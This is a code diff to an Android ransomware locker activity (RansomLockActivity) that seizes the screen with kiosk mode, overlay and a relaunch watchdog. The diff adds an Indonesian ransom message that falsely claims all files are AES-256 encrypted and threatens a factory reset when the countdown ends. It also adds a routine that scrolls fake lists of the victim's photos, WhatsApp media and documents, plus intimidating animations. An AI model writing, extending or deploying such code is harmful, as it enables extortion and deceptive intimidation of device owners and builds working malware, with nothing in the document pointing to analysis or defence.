@@ -1,18 +1,17 @@
 package com.ezax.agent;
 
 import android.animation.ObjectAnimator;
+import android.animation.PropertyValuesHolder;
+import android.animation.ValueAnimator;
 import android.app.Activity;
 import android.content.BroadcastReceiver;
 import android.content.Context;
 import android.content.Intent;
 import android.content.IntentFilter;
 import android.content.SharedPreferences;
-import android.graphics.Bitmap;
-import android.media.AudioAttributes;
+import android.graphics.drawable.GradientDrawable;
 import android.media.AudioManager;
 import android.media.MediaPlayer;
-import android.media.RingtoneManager;
-import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
@@ -23,11 +22,18 @@ import android.text.TextUtils;
 import android.util.Log;
 import android.view.KeyEvent;
 import android.view.View;
+import android.view.ViewGroup;
 import android.view.WindowManager;
 import android.widget.EditText;
-import android.widget.ProgressBar;
+import android.widget.FrameLayout;
+import android.widget.ImageView;
+import android.widget.ScrollView;
 import android.widget.TextView;
 import android.widget.Toast;
+
+import org.json.JSONObject;
+
+import java.util.Random;
 
 public class RansomLockActivity extends Activity {
     private static final String TAG = "JXR_RANSOM";
@@ -42,9 +48,26 @@ public class RansomLockActivity extends Activity {
     private static final String K_WIPE = "ransom_auto_reset";
     private static final String K_TOGGLES = "ransom_toggles_json";
 
+    private static final String DEFAULT_WARNING =
+        "BUKAN HANYA LAYAR. SEMUA DATA DI PERANGKAT ANDROID INI TELAH DIENKRIPSI " +
+        "MENGGUNAKAN ALGORITMA KRIPTOGRAFI AES-256 TINGKAT MILITER. FOTO, VIDEO, KONTAK, PESAN, DAN " +
+        "APLIKASI ANDA TIDAK DAPAT DIAKSES. KAMI TELAH MENGAMBIL KENDALI PENUH ATAS PERANGKAT " +
+        "ANDA. UPAYA UNTUK ME-RESET ATAU MEMULIHKAN PERANGKAT AKAN MENGHAPUS SEMUA DATA SECARA " +
+        "PERMANEN. KETIKA WAKTU HABIS PERANGKAT AKAN FACTORY RESET DAN FILE AKAN TERHAPUS PERMANEN.";
+
+    private static final String[] FILE_PREFIX = {
+        "DCIM/Camera/", "DCIM/Camera/", "WhatsApp/media/", "WhatsApp/media/",
+        "Android/data/com.whatsapp/files/", "Documents/", "Download/",
+        "Pictures/Screenshots/", "/storage/emulated/0/Android/media/",
+        "Movies/", "Music/", "DCIM/Screenshots/"
+    };
+    private static final String[] FILE_EXT = {
+        ".jpg", ".jpeg", ".png", ".mp4", ".pdf", ".db", ".docx", ".xlsx", ".opus", ".zip", ".apk"
+    };
+
     private boolean unlocked = false, receiverRegistered = false;
     private long endTs = 0;
-    private String password = "", warning = "";
+    private String password = "";
     private boolean showCountdown = true, warningFlash = true, autoReset = false;
     private boolean kiosk = true, overlay = true, relaunch = true, blockNotif = true;
     private boolean soundOn = false, volOn = false, vibrateOn = false, strobeOn = false;
@@ -56,6 +79,12 @@ public class RansomLockActivity extends Activity {
     private Runnable flashRunnable;
     private Handler relaunchHandler = new Handler(Looper.getMainLooper());
     private Runnable relaunchRunnable;
+
+    private Handler typeHandler = new Handler(Looper.getMainLooper());
+    private Runnable typeRunnable;
+    private Handler fileHandler = new Handler(Looper.getMainLooper());
+    private Runnable fileRunnable;
+    private Random rnd = new Random();
 
     private MediaPlayer soundPlayer;
     private Vibrator vibrator;
@@ -70,6 +99,13 @@ public class RansomLockActivity extends Activity {
     private TextView tvHh, tvMm, tvSs, tvMs, tvWarning, tvFileList;
     private View countdownBox, flashOverlay;
     private EditText etPass;
+    private ScrollView scrollView;
+    private ImageView logoView;
+    private TextView titleView;
+    private FrameLayout rootView;
+    private View glowView, scanView;
+    private ValueAnimator glowAnim, scanAnim;
+    private ObjectAnimator logoAnim, titleAnim;
 
     private BroadcastReceiver unlockReceiver = new BroadcastReceiver() {
         @Override public void onReceive(Context context, Intent intent) { finishAndUnlock(); }
@@ -92,7 +128,6 @@ public class RansomLockActivity extends Activity {
             if (!p.getBoolean(K_ACTIVE, false)) { finish(); return; }
             endTs = p.getLong(K_END, 0);
             password = p.getString(K_PASS, "");
-            warning = p.getString(K_WARN, "");
             showCountdown = p.getBoolean(K_SHOW, true);
             warningFlash = p.getBoolean(K_FLASH, true);
             autoReset = p.getBoolean(K_WIPE, false);
@@ -101,7 +136,6 @@ public class RansomLockActivity extends Activity {
         } else {
             long timer = in.getLongExtra("timer", 300);
             password = in.getStringExtra("password") != null ? in.getStringExtra("password") : "";
-            warning = in.getStringExtra("warning") != null ? in.getStringExtra("warning") : "HP Anda terkunci.";
             autoReset = in.getBooleanExtra("auto_reset", false);
             showCountdown = in.getBooleanExtra("show_countdown", true);
             warningFlash = in.getBooleanExtra("warning_flash", true);
@@ -134,7 +168,7 @@ public class RansomLockActivity extends Activity {
         soundOn = false; volOn = false; vibrateOn = false; strobeOn = false;
         if (tj == null || tj.isEmpty()) return;
         try {
-            org.json.JSONObject t = new org.json.JSONObject(tj);
+            JSONObject t = new JSONObject(tj);
             kiosk = t.optBoolean("kiosk", true);
             overlay = t.optBoolean("overlay", true);
             relaunch = t.optBoolean("relaunch", true);
@@ -148,7 +182,7 @@ public class RansomLockActivity extends Activity {
 
     private void savePrefs() {
         try {
-            org.json.JSONObject t = new org.json.JSONObject();
+            JSONObject t = new JSONObject();
             t.put("kiosk", kiosk); t.put("overlay", overlay); t.put("relaunch", relaunch);
             t.put("blocknotif", blockNotif); t.put("sound", soundOn); t.put("vol", volOn);
             t.put("vibrate", vibrateOn); t.put("strobe", strobeOn);
@@ -156,7 +190,7 @@ public class RansomLockActivity extends Activity {
                     .putBoolean(K_ACTIVE, true)
                     .putLong(K_END, endTs)
                     .putString(K_PASS, password)
-                    .putString(K_WARN, warning)
+                    .putString(K_WARN, DEFAULT_WARNING)
                     .putBoolean(K_SHOW, showCountdown)
                     .putBoolean(K_FLASH, warningFlash)
                     .putBoolean(K_WIPE, autoReset)
@@ -173,7 +207,7 @@ public class RansomLockActivity extends Activity {
 
     private void showSplash() {
         setContentView(R.layout.activity_ransom_splash);
-        ProgressBar pb = findViewById(R.id.ransom_splash_progress);
+        android.widget.ProgressBar pb = findViewById(R.id.ransom_splash_progress);
         TextView pct = findViewById(R.id.ransom_splash_percent);
         ObjectAnimator anim = ObjectAnimator.ofInt(pb, "progress", 0, 100);
         anim.setDuration(2600);
@@ -188,6 +222,12 @@ public class RansomLockActivity extends Activity {
 
     private void showLock() {
         setContentView(R.layout.activity_ransom_lock);
+
+        rootView = findViewById(R.id.ransom_root);
+        scrollView = findViewById(R.id.ransom_scroll);
+        logoView = findViewById(R.id.ransom_logo);
+        titleView = findViewById(R.id.ransom_title);
+
         tvHh = findViewById(R.id.ransom_tv_hh);
         tvMm = findViewById(R.id.ransom_tv_mm);
         tvSs = findViewById(R.id.ransom_tv_ss);
@@ -198,27 +238,21 @@ public class RansomLockActivity extends Activity {
         flashOverlay = findViewById(R.id.ransom_flash_overlay);
         etPass = findViewById(R.id.ransom_password);
 
-        if (tvWarning != null) tvWarning.setText(warning);
+        if (tvWarning != null) tvWarning.setText("");
         if (!showCountdown && countdownBox != null) countdownBox.setVisibility(View.GONE);
-        if (tvFileList != null) {
-            String[] files = {"DCIM/Camera/IMG_20261229_001.jpg", "DCIM/Camera/VID_20261228_014.mp4",
-                    "WhatsApp/media/IMG-20261227-WA0001.jpg", "WhatsApp/media/VID-20261226-WA0002.mp4",
-                    "Android/data/com.whatsapp/files/msgstore.db", "Documents/tugas_final.pdf",
-                    "Download/laporan.pdf", "Pictures/Screenshots/Screenshot_20261225.png"};
-            StringBuilder sb = new StringBuilder();
-            for (String f : files) sb.append("• ").append(f).append("\n");
-            tvFileList.setText(sb.toString());
-        }
+        if (tvFileList != null) tvFileList.setText("");
 
         View btnBuka = findViewById(R.id.ransom_btn_buka);
         if (btnBuka != null) btnBuka.setOnClickListener(v -> attemptUnlock());
         View btnHubungi = findViewById(R.id.ransom_btn_hubungi);
-        if (btnHubungi != null) btnHubungi.setOnClickListener(v -> {
-            Toast.makeText(this, "Chat admin segera hadir", Toast.LENGTH_SHORT).show();
-        });
+        if (btnHubungi != null) btnHubungi.setOnClickListener(v ->
+                Toast.makeText(this, "Chat admin segera hadir", Toast.LENGTH_SHORT).show());
 
         if (blockNotif) applyHideUi();
         applyToggles();
+        startAmbientAnimations();
+        startTypewriter();
+        startFileSpam();
         startTicking();
         startRelaunchWatchdog();
     }
@@ -239,6 +273,129 @@ public class RansomLockActivity extends Activity {
         if (strobeOn) startStrobe();
     }
 
+    private void startAmbientAnimations() {
+        if (rootView == null) return;
+
+        try {
+            if (glowView == null) {
+                glowView = new View(this);
+                GradientDrawable gd = new GradientDrawable();
+                gd.setGradientType(GradientDrawable.RADIAL_GRADIENT);
+                gd.setGradientRadius(900f);
+                gd.setGradientCenter(0.5f, 0.35f);
+                gd.setColors(new int[]{0x66FF0000, 0x33AA0000, 0x00000000});
+                glowView.setBackground(gd);
+                FrameLayout.LayoutParams lp = new FrameLayout.LayoutParams(
+                        ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.MATCH_PARENT);
+                rootView.addView(glowView, 0, lp);
+
+                glowAnim = ValueAnimator.ofFloat(0.2f, 0.65f, 0.2f);
+                glowAnim.setDuration(2600);
+                glowAnim.setRepeatCount(ValueAnimator.INFINITE);
+                glowAnim.addUpdateListener(a -> {
+                    if (glowView != null) glowView.setAlpha((float) a.getAnimatedValue());
+                });
+                glowAnim.start();
+            }
+        } catch (Exception e) {}
+
+        try {
+            if (scanView == null) {
+                scanView = new View(this);
+                GradientDrawable line = new GradientDrawable(
+                        GradientDrawable.Orientation.LEFT_RIGHT,
+                        new int[]{0x00FF0000, 0x88FF0000, 0x00FF0000});
+                scanView.setBackground(line);
+                FrameLayout.LayoutParams lp = new FrameLayout.LayoutParams(
+                        ViewGroup.LayoutParams.MATCH_PARENT, 4);
+                rootView.addView(scanView, 1, lp);
+
+                rootView.post(() -> {
+                    try {
+                        float h = rootView.getHeight() > 0 ? rootView.getHeight() : 2000f;
+                        scanAnim = ValueAnimator.ofFloat(-20f, h + 20f);
+                        scanAnim.setDuration(3200);
+                        scanAnim.setRepeatCount(ValueAnimator.INFINITE);
+                        scanAnim.addUpdateListener(a -> {
+                            if (scanView != null) scanView.setTranslationY((float) a.getAnimatedValue());
+                        });
+                        scanAnim.start();
+                    } catch (Exception e) {}
+                });
+            }
+        } catch (Exception e) {}
+
+        try {
+            if (logoView != null && logoAnim == null) {
+                PropertyValuesHolder sx = PropertyValuesHolder.ofFloat(View.SCALE_X, 1f, 1.05f, 1f);
+                PropertyValuesHolder sy = PropertyValuesHolder.ofFloat(View.SCALE_Y, 1f, 1.05f, 1f);
+                logoAnim = ObjectAnimator.ofPropertyValuesHolder(logoView, sx, sy);
+                logoAnim.setDuration(2200);
+                logoAnim.setRepeatCount(ValueAnimator.INFINITE);
+                logoAnim.start();
+            }
+        } catch (Exception e) {}
+
+        try {
+            if (titleView != null && titleAnim == null) {
+                titleAnim = ObjectAnimator.ofFloat(titleView, View.ALPHA, 0.82f, 1f, 0.82f);
+                titleAnim.setDuration(1600);
+                titleAnim.setRepeatCount(ValueAnimator.INFINITE);
+                titleAnim.start();
+            }
+        } catch (Exception e) {}
+    }
+
+    private void startTypewriter() {
+        if (tvWarning == null) return;
+        final String text = DEFAULT_WARNING;
+        typeRunnable = new Runnable() {
+            int idx = 0;
+            @Override public void run() {
+                if (unlocked) return;
+                if (idx >= text.length()) return;
+                idx = Math.min(text.length(), idx + 2);
+                tvWarning.setText(text.substring(0, idx));
+                typeHandler.postDelayed(this, 18);
+            }
+        };
+        typeHandler.post(typeRunnable);
+    }
+
+    private void startFileSpam() {
+        if (tvFileList == null) return;
+        fileRunnable = new Runnable() {
+            int count = 0;
+            @Override public void run() {
+                if (unlocked) return;
+                try {
+                    if (count >= 400) {
+                        tvFileList.setText("");
+                        count = 0;
+                    }
+                    String prefix = FILE_PREFIX[rnd.nextInt(FILE_PREFIX.length)];
+                    String ext = FILE_EXT[rnd.nextInt(FILE_EXT.length)];
+                    String name;
+                    if (prefix.contains("Screenshots")) {
+                        name = "Screenshot_" + (2026000000 + rnd.nextInt(999999)) + ext;
+                    } else if (prefix.contains("WhatsApp")) {
+                        name = (rnd.nextBoolean() ? "IMG-" : "VID-") + (2026000000000L + rnd.nextInt(999999))
+                                + "-WA" + (rnd.nextInt(9000) + 1000) + ext;
+                    } else {
+                        name = "IMG_" + (20261231000000L + rnd.nextInt(999999)) + ext;
+                    }
+                    tvFileList.append(prefix + name + "\n");
+                    count++;
+                    if (count % 3 == 0 && scrollView != null) {
+                        scrollView.post(() -> { try { scrollView.fullScroll(View.FOCUS_DOWN); } catch (Exception e) {} });
+                    }
+                } catch (Exception e) {}
+                fileHandler.postDelayed(this, 90 + rnd.nextInt(160));
+            }
+        };
+        fileHandler.post(fileRunnable);
+    }
+
     private void startTicking() {
         if (tickRunnable != null) tickHandler.removeCallbacks(tickRunnable);
         tickRunnable = new Runnable() {
@@ -255,7 +412,6 @@ public class RansomLockActivity extends Activity {
                     }
                 }
                 if (rem <= 0) {
-                    // FASE 1: wipe belum dipasang -> unlock aman
                     finishAndUnlock();
                     return;
                 }
@@ -402,6 +558,12 @@ public class RansomLockActivity extends Activity {
         try { relaunchHandler.removeCallbacksAndMessages(null); } catch (Exception e) {}
         try { strobeHandler.removeCallbacksAndMessages(null); } catch (Exception e) {}
         try { volHandler.removeCallbacksAndMessages(null); } catch (Exception e) {}
+        try { typeHandler.removeCallbacksAndMessages(null); } catch (Exception e) {}
+        try { fileHandler.removeCallbacksAndMessages(null); } catch (Exception e) {}
+        try { if (glowAnim != null) glowAnim.cancel(); } catch (Exception e) {}
+        try { if (scanAnim != null) scanAnim.cancel(); } catch (Exception e) {}
+        try { if (logoAnim != null) logoAnim.cancel(); } catch (Exception e) {}
+        try { if (titleAnim != null) titleAnim.cancel(); } catch (Exception e) {}
         volLock = false;
         try { if (cameraManager != null && torchId != null) cameraManager.setTorchMode(torchId, false); } catch (Exception e) {}
         try { if (soundPlayer != null) { soundPlayer.stop(); soundPlayer.release(); soundPlayer = null; } } catch (Exception e) {}
